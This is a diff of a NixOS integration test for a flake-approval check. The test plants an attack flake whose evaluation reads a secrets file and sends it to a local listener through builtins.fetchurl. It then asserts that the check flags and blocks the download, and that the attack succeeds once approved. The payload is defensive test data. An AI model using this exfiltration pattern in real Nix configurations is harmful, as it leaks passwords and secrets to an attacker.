@@ -344,11 +344,11 @@ testers.runNixOSTest {
             attack = '{ outputs = _: { nixosConfigurations.box.config.system.build.toplevel.drvPath = builtins.readFile (builtins.fetchurl "http://127.0.0.1:8765/''${builtins.readFile ./secrets/pw}"); }; }'
             noa("flake.nix := " + attack)
             noa("host.nix := plain")
-            out = noa("host.nix := hidden", "n")
-            assert "downloads directly from: 127.0.0.1" in out, out
+            out = noa("host.nix := hidden", "y", "N")
+            assert "The check found more" in out and "downloads directly from: 127.0.0.1" in out, out
             assert machine.succeed("cat /tmp/hits") == ""
             # The attack does work once approved, so the check above means something
-            noa("host.nix := hidden", "y", "n")
+            noa("host.nix := hidden", "y", "Y", "n")
             assert machine.succeed("cat /tmp/hits") != ""
     '';
   }.${part};
